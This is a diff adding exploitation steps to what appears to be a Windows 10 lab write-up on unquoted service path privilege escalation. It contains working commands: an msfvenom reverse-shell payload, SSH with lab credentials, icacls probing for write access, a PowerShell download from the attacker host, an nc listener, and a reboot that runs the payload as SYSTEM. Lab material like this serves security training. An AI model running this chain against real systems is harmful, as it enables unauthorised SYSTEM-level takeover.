@@ -35,5 +35,49 @@ Back in the Windows Security App, scroll further down on the Virus & threat prot
 _Insert step about enabling remote shutdowns._
 
 ## Exploitation Steps
+_Reorder Exploitation steps, the attacker needs to find out what the next folder is after the one with user write access to know what to name the payload_
+On the Kali attacker VM, open a console as root, navigate to the directory "/var/www/html" and run the command:
 
+`msfvenom -p windows/x64/shell_reverse_tcp LHOST=(Kali VM's IP address) LPORT=1337 -f exe -o Wise.exe`
 
+This will create the revers shell payload to be placed in the Unquoted Service Path. Next SSH into the windows box using the pre-cracked gandalf user credentials:
+
+`ssh gandalf@(Windows 10 IP)`
+
+`gandalf@(Windows 10 IP)'s password: gl@mdr1ng`
+
+After remoting into the Windows 10 box, locate the unquoted service path vulnerability with the command:
+
+`wmic service get name,pathname,displayname,startmode | findstr /i auto | findstr /i /v "C:\Windows\\" | findstr /i /v """`
+
+It should return: `"Wise Boot Assistant"           "C:\Program Files (x86)\Wise\Wise Care 365\BootTime.exe"`
+
+Next narrow down which folder in this path users have write permissions in using the command:
+
+`icacls "C:\Program Files (x86)"`
+
+`icacls "C:\Program Files (x86)\Wise"`
+
+etc...
+
+Keep adding on the next folder and running the command again until it returns:
+
+`BUILTIN\Users:(W)`
+
+Now that the write access folder has been located, download the reverse shell payload from the kali server using the command:
+
+`powershell -c "(new-object System.Net.WebClient).DownloadFile('http://(Kali Box's IP Address)/Wise.exe','C:\Program Files (x86)\Wise\Wise.exe')"`
+
+Open a second console on the Kali box, and run the command:
+
+`nc -nvlp 1337`
+
+This will have the kali box listen and wait to hear something on the 1337 port which was set as the LPORT in the payload. Return to the console that is SSHd into the Windows 10 box and run the command:
+
+`shutdown /r /t /0`
+
+This will restart the Windows 10 server and when it boots back up it will try to start the Wise Care service, but it will run into the Revers Shell Payload first and execute it with system level permissions. Look back at the other command prompt and it will now look something like this:
+
+_Add image here_
+
+The Unquoted Service Path exploitation has been successfully completed and you now have complete SYSTEM level access to the entire Windows 10 Server.
